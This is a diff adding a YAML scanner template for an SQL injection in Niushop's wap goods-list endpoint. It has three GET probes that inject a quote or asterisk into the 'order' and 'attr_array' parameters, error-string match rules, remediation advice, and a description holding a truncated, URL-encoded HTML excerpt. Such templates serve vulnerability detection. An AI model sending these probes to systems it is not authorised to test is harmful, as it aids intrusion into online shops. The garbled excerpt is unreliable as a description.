@@ -1,0 +1,90 @@
+Id:
+VulnIde: 'vuln-Tss-3238'
+Name: 'Niushop sql注入'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/index.php/wap/goods/getGoodsListByConditionscategory_id=1&brand_id=2&min_price=3&max_price=4&page=5&page_size=6&order=7%27&attr_array[][2]=8&spec_array[]=9'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/index.php/wap/goods/getGoodsListByConditionscategory_id=1&brand_id=2&min_price=3&max_price=4&page=5&page_size=6&order=7&attr_array[][2]=8%27&spec_array[]=9'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/index.php/wap/goods/getGoodsListByConditionscategory_id=1&brand_id=2&min_price=3&max_price=4&page=5&page_size=6&order=7&attr_array[][2]=8*&spec_array[]=9'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Niushop sql注入
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 id="02a50151" data-lake-id="c75a39a72cd6e44b80ed343a084955c4"%3ENiushop sql注入%3C/h1%3E%3Cp data-lake-id="6ac6141f3e3a5948651d995e4a5c7f3c"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434" data-lake-id="26d28414aeeb7f43178f93ffb1f47b7a"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="76606485a0c3aada7a8e05a889c62519"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb" data-lake-id="9dfebb898115de54f8879da214042ec4"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="498cb8b0b5e1a001aad5df2b9b1d1243"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90" data-lake-id="c6bad19665816d233e125c2633ce4a82"%3E三、复现过程%3C/h2%3E%3Cp data-lake-id="6b6174502af23a46f2942101041def8e"%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="67037f18" data-lake-id="910af46dc70cbd834d47252541782e85"%3Esql注入（一）%3C/h3%3E%3Cp data-lake-id="a59c3dbf0d8dabb61ff66735485d76b0"%3E%3Cbr /%3E%3C/p%3E%3Ch4 id="fbb28d10" data-lake-id="47237dbfd4716fb962e66d37162ac5e4"%3Eorder参数：%3C/h4%3E%3Cp data-lake-id="3b98e759f87cf769a21bc35a3931bbc0"%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://0-sec.org/index.php/wap/goods/getGood
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-295）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=100295
+PocType: yaml
+PocNum: 3
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Niushop sql注入
+    Description: |
+      【语料描述】Niushop sql注入
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 id="02a50151" data-lake-id="c75a39a72cd6e44b80ed343a084955c4"%3ENiushop sql注入%3C/h1%3E%3Cp data-lake-id="6ac6141f3e3a5948651d995e4a5c7f3c"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434" data-lake-id="26d28414aeeb7f43178f93ffb1f47b7a"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="76606485a0c3aada7a8e05a889c62519"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb" data-lake-id="9dfebb898115de54f8879da214042ec4"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="498cb8b0b5e1a001aad5df2b9b1d1243"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90" data-lake-id="c6bad19665816d233e125c2633ce4a82"%3E三、复现过程%3C/h2%3E%3Cp data-lake-id="6b6174502af23a46f2942101041def8e"%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="67037f18" data-lake-id="910af46dc70cbd834d47252541782e85"%3Esql注入（一）%3C/h3%3E%3Cp data-lake-id="a59c3dbf0d8dabb61ff66735485d76b0"%3E%3Cbr /%3E%3C/p%3E%3Ch4 id="fbb28d10" data-lake-id="47237dbfd4716fb962e66d37162ac5e4"%3Eorder参数：%3C/h4%3E%3Cp data-lake-id="3b98e759f87cf769a21bc35a3931bbc0"%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://0-sec.org/index.php/wap/goods/getGood
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-295）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-295)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-295). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
